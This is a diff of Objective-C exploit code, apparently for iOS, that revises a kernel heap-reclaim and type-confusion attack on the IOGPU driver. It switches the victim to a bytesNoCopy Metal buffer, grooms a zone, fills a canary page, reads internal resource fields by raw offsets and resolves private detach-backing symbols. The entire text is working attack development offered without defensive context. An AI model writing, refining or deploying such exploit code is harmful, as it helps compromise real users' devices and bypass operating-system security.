@@ -36,7 +36,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P192_BUILD @"p192-reclaim-confusion-v3-typegate"
+#define P192_BUILD @"p192-reclaim-confusion-v4-bytesnocopy"
 
 typedef mach_port_t io_service_t;
 extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *, mach_vm_size_t, int);
@@ -144,49 +144,36 @@ static void p192_guards(void) {
     }
     L([NSString stringWithFormat:@"fillers ok=%u/%u (their backing MDs now populate the zone)", fillOk, nFill]);
 
-    /* ---- S1b: the victim = an MTLBuffer resource (the P009/P122 object
-       path — detach+replace PROVEN kr=0x0 on this device). The sel8
-       fillers stay as the zone pre-groom. ---- */
-    L(@"--- S1b: MTLBuffer victim (object path) + canary fill ---");
-    SYNC();
     id<MTLDevice> mtl = MTLCreateSystemDefaultDevice();
     if (!mtl) { L(@"STOP: no Metal device"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
-    id buf = [mtl newBufferWithLength:0x4000 options:MTLResourceStorageModeShared];
-    if (!buf) { L(@"STOP: buffer alloc failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
-    /* resourceRef (p122 law: unwrap Metal, then the selector) */
-    void *ref = NULL;
-    {
-        id unwrapped = buf;
-        SEL uw = NSSelectorFromString(@"unwrapMetal");
-        if ([unwrapped respondsToSelector:uw])
-            unwrapped = ((id(*)(id,SEL))objc_msgSend)(unwrapped, uw);
-        SEL rs = NSSelectorFromString(@"resourceRef");
-        if ([unwrapped respondsToSelector:rs])
-            ref = ((void *(*)(id,SEL))objc_msgSend)(unwrapped, rs);
-    }
-    if (!ref) { L(@"STOP: no resourceRef"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
-    uint64_t (*getU64)(void *) = (uint64_t (*)(void *))dlsym(iogpu, "IOGPUResourceGetGPUVirtualAddressLength");
-    int (*getTy)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceGetType");
-    uint32_t rid = *(uint32_t *)((uint8_t *)ref + 0x30);
-    mach_port_t rconn = 0;
-    { void *d2 = *(void **)((uint8_t *)ref + 0x10); if (d2) rconn = *(uint32_t *)((uint8_t *)d2 + 0x14); }
-    int ty = getTy ? getTy(ref) : -1;
-    uint64_t glen = getU64 ? getU64(ref) : 0x4000;
-    if (!glen) glen = 0x4000;
-    L([NSString stringWithFormat:@"victim ref=%p type=0x%x rid=0x%x conn=0x%x glen=%llu",
-       ref, ty, rid, rconn, (unsigned long long)glen]);
-    /* p122's 0x80 victim was an IOSurface-backed Metal buffer (the p147
-       law); a plain newBufferWithLength buffer may report a different type
-       or the symbol may miss on this build. WARN and CONTINUE — the
-       detach/replace errnos are the honest answer either way. */
-    if (ty != 0x80)
-        L([NSString stringWithFormat:@"[warn] type=0x%x (expected 0x80 — p147's IOSurface-backed law); "
-           @"proceeding so the errnos speak", ty]);
-    void *cpu = [buf contents];
-    if (!cpu) { L(@"STOP: contents NULL"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    /* ---- S1b: the victim = a bytesNoCopy MTLBuffer (the EXACT p122
+       recipe — the type-0x80 family where detach AND the sel36 reader are
+       both device-proven) ---- */
+    L(@"--- S1b: bytesNoCopy victim (p122 recipe) + canary fill ---");
+    SYNC();
+    mach_vm_address_t vpage = 0;
+    kern_return_t vpr = mach_vm_allocate(mach_task_self(), &vpage, 0x4000, VM_FLAGS_ANYWHERE);
+    if (vpr != 0) { L(@"STOP: victim page alloc failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    void *cpu = (void *)vpage;
     volatile uint32_t *w = (volatile uint32_t *)cpu;
     for (int i = 0; i < 0x4000/4; i++) w[i] = 0xC0DEC0DEu ^ (uint32_t)i;
-    L(@"canary fill through [buf contents] done");
+    id buf = [mtl newBufferWithBytesNoCopy:cpu length:0x4000
+                      options:MTLResourceStorageModeShared deallocator:nil];
+    if (!buf) { L(@"STOP: bytesNoCopy create failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    void *ref = ((void *(*)(id, SEL))objc_msgSend)(buf, NSSelectorFromString(@"resourceRef"));
+    if (!ref) { L(@"STOP: no resourceRef"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
+    int (*getTy)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceGetType");
+    uint64_t (*getU64)(void *) = (uint64_t (*)(void *))dlsym(iogpu, "IOGPUResourceGetGPUVirtualAddressLength");
+    int ty = getTy ? getTy(ref) : -1;
+    uint32_t rid = *(uint32_t *)((uint8_t *)ref + 0x30);
+    mach_port_t rconn = 0;
+    { uint64_t a10 = 0; memcpy(&a10, (uint8_t *)ref + 0x10, 8);
+      if (a10) memcpy(&rconn, (uint8_t *)(uintptr_t)a10 + 0x14, 4); }
+    uint64_t glen = getU64 ? getU64(ref) : 0;
+    if (!glen) glen = 0x4000;
+    L([NSString stringWithFormat:@"victim ref=%p type=0x%x rid=0x%x conn=0x%x glen=%llu (page=%p)",
+       ref, ty, rid, rconn, (unsigned long long)glen, cpu]);
+    L(@"canary fill done (the victim's own backing page)");
 
     /* symbols (object path — the device-proven detach/replace) */
     int (*detachFn)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceDetachBacking");
